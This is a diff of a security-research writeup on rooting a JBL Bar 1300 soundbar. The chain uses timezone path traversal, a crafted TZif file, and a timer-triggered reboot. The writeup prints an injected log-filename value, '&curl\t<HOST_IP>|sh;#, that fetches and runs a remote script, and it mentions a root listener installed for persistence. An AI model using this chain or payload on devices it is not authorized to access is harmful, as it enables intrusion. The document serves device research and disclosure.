@@ -141,7 +141,7 @@ The bundled `curl` supports protocols `file ftp ftps http https ipfs ipns`; curl
   - `com.harman.system.updateBootup`
   - `com.harman.PeriIO.NotifySysState`
   - `com.harman.PeriIO.DSPStateChange`
-- WAMP calls with callbacks/timeouts are used by `setup-wamp`. `RestfulWamp::ComandsTimeOut()` and `ComandsDelayTimeOut()` contain paths that call `RestfulWamp::OnRebootSystem()` if the timeout/error flag is set.
+- WAMP calls with callbacks/timeouts are used by `setup-wamp`. `RestfulWamp::ComandsTimeOut()` and `ComandsDelayTimeOut()` contain paths that call `RestfulWamp::OnRebootSystem()` if the timeout/error flag is set. A successful `setAP2Reprovision` arms the 5-second `ResetComandsTimer(5, 1)` timer via `RestfulWamp::OnSetAP2Reprovision(0)`.
 
 ### Reboot plumbing
 
@@ -323,14 +323,20 @@ System-manager behavior observed/decompiled:
 
 With `name = "../../../data/etc/license"` and a crafted TZif at that path, `/etc/localtime -> /data/localtime -> /usr/share/zoneinfo/../../../data/etc/license`. This relative path handling is the primary procedure primitive.
 
-**Timeout-triggered reboot (observed in live trace):**
+**Reboot trigger (decompilation + live tests, updated 2026-12-18):**
 
-- The WAMP timezone call from `setup-wamp` timed out (~5–20 s after `setSysSetting`).
-- `setup-wamp` logged:
-  `[SetupWamp::RestfulWamp::ComandsTimeOut():807] Time out.`
-- That timeout path called `com.harman.aui.reboot`; `audio-ui` logged `wamp_on_SysReboot`; `system-manager`/`peripheral-interface` issued `com.harman.system.hwReset` / `wamp_inforMCUForceReboot ... rebootType:0`.
-- The speaker rebooted automatically. This is relied on by the procedure to make `setup-wamp` load the crafted timezone at boot.
-- If it does not auto-reboot, a manual power-cycle produces the same result.
+- `ResetfulCommand::HandleAirPlayCommand` (EA `0x172b28`) calls `SetupWamp::RestfulWamp::OnSetAP2Reprovision(result)` after `HandleSetAP2Reprovision`; success passes `0`, failure passes `1`.
+- `OnSetAP2Reprovision(0)` (`0x1953b4`) calls `ResetComandsTimer(5, 1)` (`0x19522c`), scheduling a 5-second timer whose timeout callback `RestfulWamp::ComandsTimeOut` (`0x194380`) calls `OnRebootSystem()` because the reboot flag is set. That sends `com.harman.aui.reboot`; `audio-ui` logs `wamp_on_SysReboot`; MCU reset follows (`wamp_inforMCUForceReboot ... rebootType:0`).
+- Live observation: a standalone successful `setAP2Reprovision` on the test unit rebooted roughly 15 s later. However, when `setSysSetting` immediately followed `setAP2Reprovision` (as in the original automated procedure), the first timer did not produce a reboot. Re-sending the same valid `setAP2Reprovision` after `setSysSetting`, then making no further API calls, reliably produced a reboot roughly 10–20 s later. The tool now performs this re-arm step automatically. The exact interaction with the timezone WAMP flow was not isolated.
+- Historical timeout trace still observed in early testing:
+  ```text
+  setup-wamp[1555]: [SetupWamp::RestfulWamp::ComandsTimeOut():807] Time out.
+  bonefish[664]: call ... com.harman.aui.reboot
+  audio-ui[704]: wamp_on_SysReboot : line 4336
+  bonefish[664]: call ... com.harman.system.hwReset
+  peripheral-interface[913]: wamp_inforMCUForceReboot : line 822 rebootType:0
+  ```
+- If the re-armed timer still does not restart the speaker, a manual power-cycle produces the same result.
 
 Related timezone functions in `setup-wamp`:
 
@@ -417,7 +423,7 @@ Consequences:
 
 - `setup-wamp`'s `uploadDeviceLog` uses `localtime_r()`, so once its TZ cache is initialized (at boot or first use), changing `/data/localtime` at runtime does not change `%Z`.
 - `setup-wamp`'s only `tzset()` is inside `UpdateTimezone`, reachable only from BLE setup command 4109. There is no HTTP command that calls it.
-- Therefore the procedure must reboot with `/data/localtime` already pointing to the crafted TZif so `setup-wamp` initializes with the supplied timezone. The `setSysSetting` timeout-triggered reboot provides this automatically (with manual power-cycle fallback).
+- Therefore the procedure must reboot with `/data/localtime` already pointing to the crafted TZif so `setup-wamp` initializes with the supplied timezone. The re-armed AP2 timer provides this reboot automatically (with manual power-cycle fallback).
 - Empirical confirmation: on a live process using target glibc, `localtime_r()` in a loop kept returning `EST` while `/data/localtime` was switched to `Asia/Tokyo`; changing `/data/localtime` before the process's first localtime call or after a process restart loads the new TZif.
 
 ### 8.5 TZif data construction
@@ -529,7 +535,8 @@ Note: Host glibc (2.42) may parse the TZif footer differently than the target (2
 
 - `RestfulWamp::ComandsTimeOut` (EA region ~0x194380) and `ComandsDelayTimeOut` (EA ~0x194424) contain conditional calls to `RestfulWamp::OnRebootSystem()`.
 - `SetupWamp::OnRebootSystem` sends WAMP `com.harman.aui.reboot`.
-- `setSysSetting` relative path causes the timezone WAMP call to time out; this is both a device-reboot side effect and the mechanism the procedure uses to make `setup-wamp` reload timezone at boot.
+- A successful `setAP2Reprovision` leads to `RestfulWamp::OnSetAP2Reprovision(0)` → `ResetComandsTimer(5, 1)`. When that timer expires, `ComandsTimeOut` calls `OnRebootSystem`. A failed `setAP2Reprovision` passes `1` and does not arm the timer.
+- In live tests, `setSysSetting` immediately after `setAP2Reprovision` prevented the reboot; re-sending `setAP2Reprovision` after `setSysSetting` reliably re-armed the timer and rebooted the speaker.
 - `setPowerState` (EA `0x17011c` handler) parses a `power_state` int/string and invokes `com.harman.power.powerModeSet` with `poweron_done`/`poweroff_done`/`off_charge_done` modes; it does not reboot.
 
 ### 10.8 AirPlay behavior and side effects
@@ -549,7 +556,7 @@ Note: Host glibc (2.42) may parse the TZif footer differently than the target (2
 
 - **Final root access run (automated package):**
   - `getDeviceInfo` before: `JBL BAR 1300`, fw `25.52.31.80.00`, uuid `<DEVICE_UUID>`.
-  - `setAP2Reprovision` + `setSysSetting` → target rebooted with `/data/localtime -> crafted license`.
+  - `setAP2Reprovision` + `setSysSetting` + AP2 re-arm → target rebooted with `/data/localtime -> crafted license`.
   - After reboot, `getDeviceInfo` UUID reported `TZif2XXX\nYYYYYYYYYYY`; target timezone showed data abbreviation.
   - `uploadDeviceLog` generated filename ending:
     `_2026-Dec-17_07-16-06_'&curl\t<HOST_IP>|sh;#.tgz`
@@ -557,7 +564,7 @@ Note: Host glibc (2.42) may parse the TZif footer differently than the target (2
   - Restore output: `/data/localtime` and `/data/share/chrome/localtime` → `/usr/share/zoneinfo/Region/CityB`; `/data/etc/license` 331 bytes.
   - UUID after restore: original.
   - Persistence listener installed with random token; verified; second reboot returned root listener with uptime `25.77 s`.
-- **Auto-reboot trace excerpt (setSysSetting-only test):**
+- **Timeout trace observed in early testing:**
   ```text
   setup-wamp[1555]: [SetupWamp::RestfulWamp::ComandsTimeOut():807] Time out.
   bonefish[664]: call ... com.harman.aui.reboot
@@ -565,7 +572,11 @@ Note: Host glibc (2.42) may parse the TZif footer differently than the target (2
   bonefish[664]: call ... com.harman.system.hwReset
   peripheral-interface[913]: wamp_inforMCUForceReboot : line 822 rebootType:0
   ```
-  The board went offline and booted back with `/data/localtime` still pointing at the crafted marker TZif.
+  The board went offline and booted back with `/data/localtime` still pointing at the crafted marker TZif. Later live tests showed the reliable trigger is the 5-second timer armed by a successful `setAP2Reprovision`; the tool re-arms it after `setSysSetting`.
+- **Patched tool verification run:**
+  - Stage 1 `setAP2Reprovision` + Stage 2 `setSysSetting` + Stage 3 AP2 re-arm → target offline, target returned on port 443 after ~33.4 s (same IP on the test LAN).
+  - `uploadDeviceLog` produced the expected `%Z` filename, root callback verified `uid=0(root)`, state restored, listener installed, and the second (verification) reboot returned the listener with fresh uptime.
+  - DHCP-change rediscovery uses old IP → mDNS → local `/24` scan and accepts only serial/`wlan0_mac`/`mac`/UUID matches; this path is used when the address changes after reboot.
 - **Target-glibc TZ cache test:** a dynamically linked ARM test binary using target libc was run on the unit while `/data/localtime` was switched to `Asia/Tokyo`; `localtime_r()`/`strftime("%Z")` stayed `EST`, proving the cache behavior described in §8.4.
 - **AirPlay check (post-root/reboot):** `/usr/bin/airplay` running; port 7000 listening IPv4+IPv6; mDNS `JBL BAR 1300` via `_airplay._tcp` and `_raop._tcp`; `/info` 200 OK with AirTunes/366.0; `/data/apple/airplay.plist` regenerated.
 
@@ -578,6 +589,7 @@ Note: Host glibc (2.42) may parse the TZif footer differently than the target (2
   - `HandleUploadDeviceLogCommand` (0x189df4)
   - `HandleSetAP2Reprovision` (0x17233c)
   and live testing proved the full root chain. Those old sections remain useful for the device inventory and dead-end list but are superseded for the final access path.
+- **Reboot mechanism and target IP (2026-12-18):** Earlier notes attributed the automatic reboot to a `setSysSetting` WAMP timeout. Decompilation and live tests showed that a successful `setAP2Reprovision` arms the 5-second `ResetComandsTimer(5, 1)` via `RestfulWamp::OnSetAP2Reprovision(0)`; when `setSysSetting` followed immediately the first timer did not reboot the speaker, while re-sending `setAP2Reprovision` after `setSysSetting` reliably did. The tool now re-arms the timer. It also rediscovers a changed DHCP IP by matching serial/MAC through old IP, mDNS, or local `/24` scan.
 - Earlier `/usr/bin/wpa_cli` "logging stub" finding was a local research artifact; real `/usr/sbin/wpa_cli` exists. The SSID/PSK command template in `setup-wamp` is still latent/unconfirmed rather than proven live.
 - Earlier claims that the bar never enumerates USB / no network root route were true for the tests at that time; the mTLS HTTP API chain (AP2 file write → timezone relative path → `%Z` filename handling) was found later and successfully used for persistent root.
 - Earlier notes described the app client cert as `oneappca`; the embedded working client identity for the access package is the Linkplay self-signed `client.pem` extracted from the app/public JBL toolkit and is accepted by this firmware.
@@ -607,8 +619,8 @@ The generic JBL/Linkplay mTLS client identity used for local API access is distr
 ## 14. Open questions and caveats
 
 - **Cross-firmware applicability:** The same handler names/layout are likely present on related JBL/Linkplay bars, but command names, struct offsets, and `/data` layout could differ. This work verified only `25.52.31.80.00` on a Bar 1300X. Older `23.16.21.80.00` was extracted but not used end-to-end.
-- **Automatic reboot dependency:** `setSysSetting` normally triggers the timeout/reboot path observed in testing. If a different firmware/timing lets the WAMP call succeed, the tool falls back to waiting for a manual power-cycle. The localtime symlink persisted across the tested hard reset; a filesystem flush race is conceivable but was not observed across multiple attempts.
+- **Automatic reboot dependency:** the reliable trigger is the ~5 s timer armed by a successful `setAP2Reprovision`; the tool re-arms it after `setSysSetting` because the first timer did not fire when the timezone call followed immediately. If a different firmware/timing still prevents it, the tool falls back to waiting for a manual power-cycle. The localtime symlink persisted across the tested hard reset; a filesystem flush race is conceivable but was not observed across multiple attempts.
 - **AirPlay pairing state:** `do_prepare_provision.sh` deletes old pairing files. AirPlay service remains healthy; existing Apple pairings may need to be re-established manually.
 - **`/data/etc/license.org`:** left in place as the original-license backup; remove manually if a minimal footprint is desired after confirming `/data/etc/license` matches.
-- **Target IP stability:** the procedure waits for the speaker to reboot; if DHCP assigns a different IP, the tool loses the target. Reserve the lease or update the IP and retry.
+- **Target IP stability:** the procedure waits for the speaker to reboot and rediscovers it if DHCP assigns a different IP (old IP, mDNS, local `/24` scan; matched by serial/MAC). If discovery is blocked on the network, reserve the lease or pass the new address explicitly after confirming it is the same speaker.
 - **Encrypted/obfuscated details not validated:** some older findings about Tidal/UPnP media URL handling and `OnLocalConnectAp` reachability remain static/latent; they are documented as such rather than as confirmed primitives.
